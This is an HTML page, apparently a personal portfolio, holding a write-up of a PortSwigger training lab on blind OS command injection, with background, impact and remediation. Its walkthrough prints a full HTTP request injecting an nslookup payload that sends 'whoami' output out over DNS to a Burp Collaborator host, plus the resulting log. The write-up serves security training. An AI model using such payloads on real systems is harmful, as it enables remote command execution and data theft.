@@ -1,0 +1,461 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Lab 14: Blind OS Command Injection (OOB Exfiltration) — PortSwigger Writeup | Kun Poonkasetvatana</title>
+  <!-- Immediate Theme Application (Prevents FOUT) -->
+  <script>
+    (function() {
+      try {
+        var theme = localStorage.getItem('theme');
+        if (theme) {
+          document.documentElement.setAttribute('data-theme', theme);
+        } else if (window.matchMedia && window.matchMedia('(prefers-color-scheme: dark)').matches) {
+          document.documentElement.setAttribute('data-theme', 'dark');
+        }
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="stylesheet" href="../style.css?v=5.3"/>
+  <link rel="preconnect" href="https://fonts.googleapis.com"/>
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin/>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Inter:wght@400;500;600;700;800&family=Sarabun:wght@300;400;500;600&display=swap" rel="stylesheet"/>
+</head>
+<body class="writeup-page">
+
+  <!-- TOP NAVBAR -->
+  <nav class="navbar">
+    <div class="nav-inner">
+      <a href="../index.html" class="nav-logo">
+        <span class="logo-badge">&gt;</span> Kun Poonkasetvatana
+        <span class="logo-handle">(@OfflineDevc)</span>
+      </a>
+      <div class="nav-links">
+        <a href="../index.html" class="nav-link-item">Home</a>
+        <a href="../index.html#writeups" class="nav-link-item">THM</a>
+        <a href="../index.html#portswigger" class="nav-link-item active">PortSwigger</a>
+        <a href="../index.html#about" class="nav-link-item">About</a>
+
+        <!-- Theme Toggle Button -->
+        <button class="theme-toggle-btn" id="themeToggle" type="button" aria-label="Toggle Dark/Light Mode" title="Toggle Dark/Light Mode">
+          <svg class="sun-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="5"></circle>
+            <line x1="12" y1="1" x2="12" y2="3"></line>
+            <line x1="12" y1="21" x2="12" y2="23"></line>
+            <line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line>
+            <line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line>
+            <line x1="1" y1="12" x2="3" y2="12"></line>
+            <line x1="21" y1="12" x2="23" y2="12"></line>
+            <line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line>
+            <line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line>
+          </svg>
+          <svg class="moon-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path>
+          </svg>
+        </button>
+
+        <div class="nav-social-pills">
+          <a href="https://tryhackme.com/p/Distowel" target="_blank" rel="noopener" class="pill-social" title="TryHackMe Profile">THM</a>
+          <a href="https://profile.hackthebox.com/profile/01a11ceb-de8c-7382-a00c-8fab28836ef1" target="_blank" rel="noopener" class="pill-social" title="HackTheBox Profile">HTB</a>
+          <a href="https://www.linkedin.com/in/kun-poonkasetvatana-4b6317326/" target="_blank" rel="noopener" class="pill-social" title="LinkedIn Profile">IN</a>
+          <a href="https://github.com/OfflineDevc" target="_blank" rel="noopener" class="pill-social" title="GitHub Profile">GH</a>
+        </div>
+      </div>
+    </div>
+  </nav>
+
+  <!-- WRITEUP HERO HEADER -->
+  <header class="writeup-hero">
+    <div class="writeup-hero-inner">
+      <div class="hero-top-meta">
+        <a href="../index.html#portswigger" class="back-link">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>
+          All PortSwigger Labs
+        </a>
+        <div class="author-hero-pill">
+          <span class="author-live-dot"></span>
+          <span>Author: <strong>Kun Poonkasetvatana</strong> (@OfflineDevc) · Published: 22 Dec 2026</span>
+        </div>
+      </div>
+
+      <div class="hero-main-row">
+        <div class="hero-title-group">
+          <span class="room-platform-badge">PORTSWIGGER WEB SECURITY ACADEMY</span>
+          <h1 class="writeup-title">Lab 14: Blind OS Command Injection (OOB Exfiltration)</h1>
+          <p class="writeup-room-desc">Injecting ||nslookup `whoami`.<collaborator>|| into POST /feedback/submit to exfiltrate the OS username via Burp Collaborator DNS logs.</p>
+        </div>
+
+        <div class="writeup-badges">
+          <span class="badge diff-hard">Critical</span>
+          <span class="badge badge-os">Injection</span>
+          <span class="badge badge-platform">PortSwigger</span>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <!-- MOBILE SIDEBAR TOGGLE BAR -->
+  <div class="mobile-sidebar-bar">
+    <button class="mobile-sidebar-toggle" id="sidebarToggle" type="button">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="3" y1="12" x2="21" y2="12"></line><line x1="3" y1="6" x2="21" y2="6"></line><line x1="3" y1="18" x2="21" y2="18"></line></svg>
+      <span>Browse PortSwigger Labs</span>
+    </button>
+    <span style="font-size: 13px; font-weight: 500; color: var(--text-secondary);">Lab 14 (Injection)</span>
+  </div>
+
+  <!-- BACKDROP OVERLAY FOR MOBILE SIDEBAR -->
+  <div class="sidebar-overlay" id="sidebarOverlay"></div>
+
+  <!-- MAIN THREE-COLUMN LAYOUT -->
+  <div class="writeup-layout">
+    <aside class="writeup-sidebar" id="sidebar">
+  <div class="sidebar-author-box">
+    <div class="sidebar-author-name">Kun Poonkasetvatana</div>
+    <div class="sidebar-author-meta">
+      <span class="author-badge-tag">@OfflineDevc</span>
+      <span class="author-badge-thm">PortSwigger Labs</span>
+    </div>
+  </div>
+  <div class="sidebar-header">
+    <span>PORTSWIGGER LABS</span>
+    <span>16 LABS</span>
+  </div>
+  <nav class="sidebar-menu">
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-hard"></span><span>ACCESS CONTROL & AUTH</span></div>
+        <span class="badge diff-hard">4 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab01-idor.html" class="sidebar-link" title="Lab 01: Insecure Direct Object References (IDOR)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Insecure Direct Object References (IDOR)</span>
+            <span class="sidebar-os-badge">Lab 01</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab02-multi-step-access-control.html" class="sidebar-link" title="Lab 02: Multi-Step Process with No Access Control">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Multi-Step Process with No Access Control</span>
+            <span class="sidebar-os-badge">Lab 02</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab03-2fa-broken-logic.html" class="sidebar-link" title="Lab 03: 2FA Broken Logic">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">2FA Broken Logic</span>
+            <span class="sidebar-os-badge">Lab 03</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab04-password-reset-poisoning.html" class="sidebar-link" title="Lab 04: Password Reset Poisoning via Middleware">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Password Reset Poisoning via Middleware</span>
+            <span class="sidebar-os-badge">Lab 04</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-medium"></span><span>BUSINESS LOGIC & API</span></div>
+        <span class="badge diff-medium">4 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab05-insufficient-workflow-validation.html" class="sidebar-link" title="Lab 05: Insufficient Workflow Validation">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Insufficient Workflow Validation</span>
+            <span class="sidebar-os-badge">Lab 05</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab06-infinite-money-logic-flow.html" class="sidebar-link" title="Lab 06: Infinite Money Logic Flaw">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Infinite Money Logic Flaw</span>
+            <span class="sidebar-os-badge">Lab 06</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab07-mass-assignment.html" class="sidebar-link" title="Lab 07: Exploiting a Mass Assignment Vulnerability">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Exploiting a Mass Assignment Vulnerability</span>
+            <span class="sidebar-os-badge">Lab 07</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab08-sspp-query-string.html" class="sidebar-link" title="Lab 08: Server-Side Parameter Pollution in Query String">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Server-Side Parameter Pollution in Query String</span>
+            <span class="sidebar-os-badge">Lab 08</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-medium"></span><span>RACE CONDITIONS</span></div>
+        <span class="badge diff-medium">2 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab09-multi-endpoint-race-conditions.html" class="sidebar-link" title="Lab 09: Multi-Endpoint Race Conditions">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Multi-Endpoint Race Conditions</span>
+            <span class="sidebar-os-badge">Lab 09</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab10-rate-limit-race-conditions.html" class="sidebar-link" title="Lab 10: Bypassing Rate Limits via Race Conditions">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Bypassing Rate Limits via Race Conditions</span>
+            <span class="sidebar-os-badge">Lab 10</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-hard"></span><span>INJECTION</span></div>
+        <span class="badge diff-hard">4 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab11-blind-sqli-conditional-errors.html" class="sidebar-link" title="Lab 11: Blind SQL Injection with Conditional Errors">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind SQL Injection with Conditional Errors</span>
+            <span class="sidebar-os-badge">Lab 11</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab12-blind-sqli-oob.html" class="sidebar-link" title="Lab 12: Blind SQL Injection with OOB Exfiltration">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind SQL Injection with OOB Exfiltration</span>
+            <span class="sidebar-os-badge">Lab 12</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab13-nosql-operator-injection.html" class="sidebar-link" title="Lab 13: NoSQL Operator Injection (Unknown Fields)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">NoSQL Operator Injection (Unknown Fields)</span>
+            <span class="sidebar-os-badge">Lab 13</span>
+          </a>
+        </li>
+        <li class="sidebar-item active">
+          <a href="portswigger-lab14-blind-os-command-injection-oob.html" class="sidebar-link" title="Lab 14: Blind OS Command Injection (OOB Exfiltration)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind OS Command Injection (OOB Exfiltration)</span>
+            <span class="sidebar-os-badge">Lab 14</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-easy"></span><span>FILE UPLOAD & RCE</span></div>
+        <span class="badge diff-easy">2 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab15-polyglot-webshell-upload.html" class="sidebar-link" title="Lab 15: RCE via Polyglot Web Shell Upload">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">RCE via Polyglot Web Shell Upload</span>
+            <span class="sidebar-os-badge">Lab 15</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab16-webshell-race-condition.html" class="sidebar-link" title="Lab 16: Web Shell Upload via Race Condition">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Web Shell Upload via Race Condition</span>
+            <span class="sidebar-os-badge">Lab 16</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+  </nav>
+  <div style="margin-top: 24px; padding-top: 14px; border-top: 1px solid var(--border-light);">
+    <a href="../index.html#portswigger" class="back-link">
+      <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>
+      <span>Back to Portfolio Grid</span>
+    </a>
+  </div>
+</aside>
+
+    <main class="writeup-main">
+      <article class="writeup-content">
+<h2 id="1-executive-summary-amp-lab-overview">1. Executive Summary &amp; Lab Overview</h2>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Metric</th>
+<th style="text-align: left;">Details</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><strong>Lab Title</strong></td>
+<td style="text-align: left;">Blind OS Command Injection with Out-of-Band Data Exfiltration</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Platform</strong></td>
+<td style="text-align: left;">PortSwigger Web Security Academy</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Vulnerability Category</strong></td>
+<td style="text-align: left;">Injection / OS Command Injection (OWASP A03:2021)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Severity</strong></td>
+<td style="text-align: left;">Critical</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Target Endpoint</strong></td>
+<td style="text-align: left;"><code>POST /feedback/submit</code> (<code>email</code> parameter)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Root Cause</strong></td>
+<td style="text-align: left;">User-supplied <code>email</code> value is passed unsanitized to an OS shell command (<code>sendmail</code> / mail script) without output reflection</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Primary Tools</strong></td>
+<td style="text-align: left;">Burp Suite Professional (Proxy, Repeater, Burp Collaborator)</td>
+</tr>
+</tbody>
+</table>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261218133605.png" /></p>
+<h3 id="attack-chain-summary">Attack Chain Summary</h3>
+<ol>
+<li><strong>Feature Reconnaissance</strong>: Explored the application and located the <strong>Submit Feedback</strong> form (<code>POST /feedback/submit</code>), hypothesizing that the <code>email</code> field might be passed to a backend mail command.</li>
+<li><strong>OOB Command Injection Payload</strong>: Injected <code>||nslookup+</code>whoami<code>.&lt;collaborator-subdomain&gt;||</code> into the <code>email</code> parameter via Burp Repeater.</li>
+<li><strong>DNS Exfiltration</strong>: Polled Burp Collaborator and observed a type-A DNS lookup for <code>peter-kaWj9i.&lt;collaborator-subdomain&gt;</code>, revealing the OS user <code>peter-kaWj9i</code>.</li>
+<li><strong>Verification</strong>: Submitted the exfiltrated <code>whoami</code> output (<code>peter-kaWj9i</code>) to solve the lab.</li>
+</ol>
+<hr />
+<h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
+<p><strong>Blind OS command injection with out-of-band (OOB) data exfiltration</strong> occurs when an application embeds user input into an operating system shell command executed asynchronously or without returning <code>stdout</code>/<code>stderr</code> in the HTTP response.</p>
+<h3 id="technical-mechanism">Technical Mechanism</h3>
+<ol>
+<li><strong>Shell Command Separators</strong>: Characters such as <code>;</code>, <code>&amp;</code>, <code>&amp;&amp;</code>, <code>|</code>, <code>||</code>, backticks (<code>`cmd`</code>), and <code>$(cmd)</code> allow breaking out of the intended command and executing arbitrary OS commands.</li>
+<li><strong>Out-of-Band Channel</strong>: Because output is not reflected in the HTTP response, attackers use OS network utilities (<code>nslookup</code>, <code>dig</code>, <code>curl</code>, <code>wget</code>) to transmit command output externally—with <strong>DNS</strong> being preferred since egress firewalls rarely block DNS resolution.</li>
+<li><strong>Command Substitution Exfiltration</strong>: Embedding <code>`whoami`</code> or <code>$(whoami)</code> inside a hostname forces the shell to evaluate the command first and prepend its output as a DNS subdomain sent to Burp Collaborator. <em>(DNS labels are capped at 63 characters and disallow spaces/newlines.)</em></li>
+</ol>
+<hr />
+<h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
+<h3 id="31-identifying-the-feedback-submission-vector">3.1 Identifying the Feedback Submission Vector</h3>
+<p>After accessing the lab web server, we reviewed its functionality and navigated to the <strong>Feedback</strong> submission page.</p>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000248.png" /></p>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000353.png" /></p>
+<p>Submitting a test feedback form allowed us to capture <code>POST /feedback/submit</code> in Burp Suite Proxy and send it to Repeater.</p>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000510.png" /></p>
+<h3 id="32-injecting-the-oob-nslookup-payload">3.2 Injecting the OOB <code>nslookup</code> Payload</h3>
+<p>In Burp Repeater, we modified the <code>email</code> parameter to append a shell command separator (<code>||</code>) and <code>nslookup</code> with command substitution for <code>whoami</code> targeting our Burp Collaborator domain:</p>
+<pre><code class="language-http">POST /feedback/submit HTTP/2
+Host: &lt;lab-instance&gt;.web-security-academy.net
+Cookie: session=&lt;SESSION_TOKEN&gt;
+Content-Type: application/x-www-form-urlencoded
+
+csrf=&lt;CSRF_TOKEN&gt;&amp;name=username&amp;email=email%40gmail.com||nslookup+`whoami`.lxmm6wfz6nt9ytn4hqqmpc4nqew8kz8o.oastify.com||&amp;subject=subject&amp;message=message.
+</code></pre>
+<h3 id="33-capturing-whoami-output-in-burp-collaborator">3.3 Capturing <code>whoami</code> Output in Burp Collaborator</h3>
+<p>Polling <strong>Burp Collaborator</strong> revealed an incoming DNS type-A lookup containing the executed <code>whoami</code> result as the subdomain prefix:</p>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000755.png" /></p>
+<pre><code class="language-text">The Collaborator server received a DNS lookup of type A for the domain name peter-kaWj9i.lxmm6wfz6nt9ytn4hqqmpc4nqew8kz8o.oastify.com.
+</code></pre>
+<p>Thus, the server OS user is <code>peter-kaWj9i</code>. Submitting this value solved the lab.</p>
+<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000837.png" /></p>
+<hr />
+<h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
+<ul>
+<li><strong>Remote Code Execution (RCE)</strong>: Attackers gain arbitrary OS command execution on the application host, enabling reverse shells and persistent backdoors.</li>
+<li><strong>Credential &amp; Secret Theft</strong>: Environment variables, application configuration files, database credentials, and private keys can be exfiltrated over DNS.</li>
+<li><strong>Lateral Movement Pivot</strong>: Compromised web hosts serve as staging points to scan and attack internal corporate networks.</li>
+<li><strong>Operational &amp; Regulatory Risk</strong>: Full server compromise causes service downtime and triggers GDPR/PDPA breach obligations.</li>
+</ul>
+<hr />
+<h2 id="5-remediation-amp-security-controls">5. Remediation &amp; Security Controls</h2>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Vulnerability</th>
+<th style="text-align: left;">Impact</th>
+<th style="text-align: left;">Recommended Remediation</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><strong>OS Command Injection in <code>POST /feedback/submit</code></strong></td>
+<td style="text-align: left;">Arbitrary OS command execution and DNS data exfiltration.</td>
+<td style="text-align: left;">Avoid invoking OS shell commands from web code; use native language mail libraries/APIs instead. Where external binaries are unavoidable, pass arguments as a parameterized array without shell invocation and strictly allowlist inputs.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Unrestricted Egress DNS/HTTP</strong></td>
+<td style="text-align: left;">Compromised server exfiltrates data to external attacker domains.</td>
+<td style="text-align: left;">Apply egress firewall filtering to restrict outbound DNS/HTTP connections from application servers.</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="6-tools-used">6. Tools Used</h2>
+<ul>
+<li><strong>Burp Suite Professional (Proxy &amp; Repeater)</strong>: Intercepting <code>POST /feedback/submit</code> and injecting the <code>||nslookup+</code>whoami<code>...||</code> payload.</li>
+<li><strong>Burp Collaborator</strong>: Capturing the out-of-band DNS lookup containing <code>peter-kaWj9i</code>.</li>
+</ul>
+      </article>
+
+      <!-- PREV / NEXT NAVIGATION -->
+      
+    <nav class="writeup-pagination">
+      <a href="portswigger-lab13-nosql-operator-injection.html" class="pagination-card">
+        <span class="pagination-sub">← PREVIOUS LAB</span>
+        <span class="pagination-title">Lab 13: NoSQL Operator Injection (Unknown Fields)</span>
+        <div class="pagination-badges-row">
+          <span class="pagination-badge">Critical</span>
+          <span class="pagination-badge">Injection</span>
+        </div>
+      </a>
+      <a href="portswigger-lab15-polyglot-webshell-upload.html" class="pagination-card" style="text-align: right;">
+        <span class="pagination-sub">NEXT LAB →</span>
+        <span class="pagination-title">Lab 15: RCE via Polyglot Web Shell Upload</span>
+        <div class="pagination-badges-row" style="justify-content: flex-end;">
+          <span class="pagination-badge">Critical</span>
+          <span class="pagination-badge">File Upload & RCE</span>
+        </div>
+      </a>
+    </nav>
+    
+    </main>
+
+    <aside class="toc-sidebar">
+  <div class="toc-title">ON THIS PAGE</div>
+  <ul class="toc-menu">
+    <li><a href="#1-executive-summary-amp-lab-overview" class="toc-link">1. Executive Summary &amp; Lab Overview</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#attack-chain-summary" class="toc-link">Attack Chain Summary</a></li>
+    <li><a href="#2-vulnerability-background" class="toc-link">2. Vulnerability Background</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#technical-mechanism" class="toc-link">Technical Mechanism</a></li>
+    <li><a href="#3-exploitation-walkthrough" class="toc-link">3. Exploitation Walkthrough</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-identifying-the-feedback-submission-vector" class="toc-link">3.1 Identifying the Feedback Submission Vector</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-injecting-the-oob-nslookup-payload" class="toc-link">3.2 Injecting the OOB nslookup Payload</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#33-capturing-whoami-output-in-burp-collaborator" class="toc-link">3.3 Capturing whoami Output in Burp Collaborator</a></li>
+    <li><a href="#4-business-impact-amp-risk-assessment" class="toc-link">4. Business Impact &amp; Risk Assessment</a></li>
+    <li><a href="#5-remediation-amp-security-controls" class="toc-link">5. Remediation &amp; Security Controls</a></li>
+    <li><a href="#6-tools-used" class="toc-link">6. Tools Used</a></li>
+  </ul>
+</aside>
+  </div>
+
+  <!-- FOOTER -->
+  <footer class="footer">
+    <div class="footer-inner">
+      <p style="font-weight: 600; color: var(--text-main); margin-bottom: 6px;">Security Research &amp; Writeups Archive</p>
+      <p class="footer-copy">Built with classic minimalist design by <a href="https://github.com/OfflineDevc" target="_blank">OfflineDevc</a> ·
+         <a href="https://tryhackme.com/p/Distowel" target="_blank">TryHackMe</a> ·
+         <a href="https://profile.hackthebox.com/profile/01a11ceb-de8c-7382-a00c-8fab28836ef1" target="_blank">HackTheBox</a> ·
+         <a href="https://www.linkedin.com/in/kun-poonkasetvatana-4b6317326/" target="_blank">LinkedIn</a></p>
+    </div>
+  </footer>
+
+  <script src="../script.js?v=5.3"></script>
+</body>
+</html>
